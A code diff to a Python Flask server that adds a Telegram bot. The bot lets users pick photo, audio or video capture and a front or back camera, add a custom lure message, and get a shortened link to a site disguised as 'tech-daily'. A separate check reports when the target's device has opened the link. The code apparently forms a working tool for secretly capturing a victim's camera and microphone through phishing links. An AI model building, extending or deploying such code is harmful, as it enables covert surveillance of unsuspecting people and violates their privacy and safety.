@@ -101,9 +101,16 @@ def cleanup_worker():
         except Exception as e: print(f"[cleanup err] {e}")
         time.sleep(30)
 
+# --- TELEGRAM BOT SETUP ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE")
 WEBSITE_URL = os.environ.get("WEBSITE_URL", "https://tech-daily-z7kg.onrender.com")
+CHANNELS = [
+    {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
+    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -1003835376484},
+    {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
+]
 bot = telebot.TeleBot(BOT_TOKEN)
+user_states = {}
 
 def login_required(f):
     @wraps(f)
@@ -205,6 +212,12 @@ def send_command():
     data = request.get_json() or {}
     cmd_type = data.get('type')
     admin_id = request.admin_id
+    
+    # CHECK IF DEVICE IS ONLINE (Agar last update 2 min se purana hai toh offline)
+    last_upd = load_meta().get(admin_id, {}).get("last_update", 0)
+    if time.time() - last_upd > 120:
+        return jsonify({"status": "offline", "message": "Device is Offline or Link not opened yet."})
+        
     cmds = load_cmds()
     if admin_id not in cmds: cmds[admin_id] = []
     cmds[admin_id].append({"type": cmd_type, "time": time.time()})
@@ -298,6 +311,77 @@ def serve_media(admin_id, media_type, filename):
 def run_flask():
     port = int(os.environ.get("PORT", 8080))
     app.run(host="0.0.0.0", port=port, threaded=True)
+
+# --- TELEGRAM BOT LOGIC ---
+def shorten_url(long_url):
+    try:
+        encoded_url = urllib.parse.quote(long_url, safe='')
+        r = requests.get(f"https://clck.ru/--?url={encoded_url}", timeout=5)
+        if r.status_code == 200 and r.text.startswith("http"): return r.text.strip()
+    except Exception: pass
+    return long_url
+
+def check_user_joined(user_id):
+    for ch in CHANNELS:
+        try:
+            member = bot.get_chat_member(ch["chat_id"], user_id)
+            if member.status not in ['member', 'administrator', 'creator']: return False
+        except Exception: pass
+    return True
+
+def show_actions(chat_id, user_name):
+    markup = types.InlineKeyboardMarkup(row_width=1)
+    markup.add(
+        types.InlineKeyboardButton("📸  𝗣𝗛𝗢𝗧𝗢", callback_data="act_photo"),
+        types.InlineKeyboardButton("🎙️  𝗔𝗨𝗗𝗜𝗢", callback_data="act_audio"),
+        types.InlineKeyboardButton("🎥  𝗩𝗜𝗗𝗘𝗢", callback_data="act_video"),
+        types.InlineKeyboardButton("🔥  𝗕𝗢𝗧𝗛", callback_data="act_both")
+    )
+    bot.send_message(chat_id, f"👑 *WELCOME TO ELITE, {user_name}!* 👑\n\n🎯 *Choose Mode:*", reply_markup=markup, parse_mode="Markdown")
+
+@bot.message_handler(commands=['start'])
+def start_cmd(message):
+    chat_id = message.chat.id; user_id = message.from_user.id; user_name = message.from_user.first_name or "Brother"
+    if check_user_joined(user_id): show_actions(chat_id, user_name)
+    else:
+        markup = types.InlineKeyboardMarkup(row_width=1)
+        for i, ch in enumerate(CHANNELS, start=1): markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗢𝗜𝗡 {i}", url=ch['url']))
+        markup.add(types.InlineKeyboardButton("✅  𝗩𝗘𝗥𝗜𝗙𝗬", callback_data="verify_join"))
+        bot.send_message(chat_id, "Join channels and Verify.", reply_markup=markup)
+
+@bot.callback_query_handler(func=lambda call: call.data == "verify_join")
+def verify_callback(call):
+    if check_user_joined(call.from_user.id):
+        bot.delete_message(call.message.chat.id, call.message.message_id); show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
+    else: bot.answer_callback_query(call.id, "❌ Join all!", show_alert=True)
+
+@bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
+def action_step(call):
+    chat_id = call.message.chat.id; act = call.data.split("_")[1]
+    if act == 'audio': user_states[chat_id] = {"act": act, "cam": "none"}; ask_for_message(chat_id, call.message.message_id)
+    else:
+        user_states[chat_id] = {"act": act}
+        markup = types.InlineKeyboardMarkup(row_width=2)
+        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗥𝗢𝗡𝗧", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗔𝗖𝗞", callback_data="cam_back"))
+        bot.edit_message_text("Select Camera:", chat_id, call.message.message_id, reply_markup=markup)
+
+@bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
+def camera_step(call):
+    chat_id = call.message.chat.id; cam = call.data.split("_")[1]; act = user_states[chat_id]["act"]; user_states[chat_id]["cam"] = cam; ask_for_message(chat_id, call.message.message_id)
+
+def ask_for_message(chat_id, msg_id):
+    user_states[chat_id]["step"] = "awaiting_msg"
+    bot.edit_message_text("Enter Custom Message:", chat_id, msg_id)
+
+@bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
+def handle_custom_msg(message):
+    chat_id = message.chat.id; custom_msg = message.text or ""; act = user_states[chat_id]["act"]; cam = user_states[chat_id]["cam"]; user_states[chat_id]["step"] = None
+    encoded_msg = urllib.parse.quote(custom_msg, safe='')
+    long_link = f"{WEBSITE_URL}/?admin_id={chat_id}&chat_id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
+    short_link = shorten_url(long_link)
+    markup = types.InlineKeyboardMarkup(row_width=1)
+    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗣𝗘𝗡 𝗟𝗜𝗡𝗞", url=short_link))
+    bot.send_message(chat_id, f"✅ Link:\n`{short_link}`\n⏳ 10 min.", reply_markup=markup, parse_mode="Markdown")
 
 if __name__ == "__main__":
     threading.Thread(target=cleanup_worker, daemon=True).start()
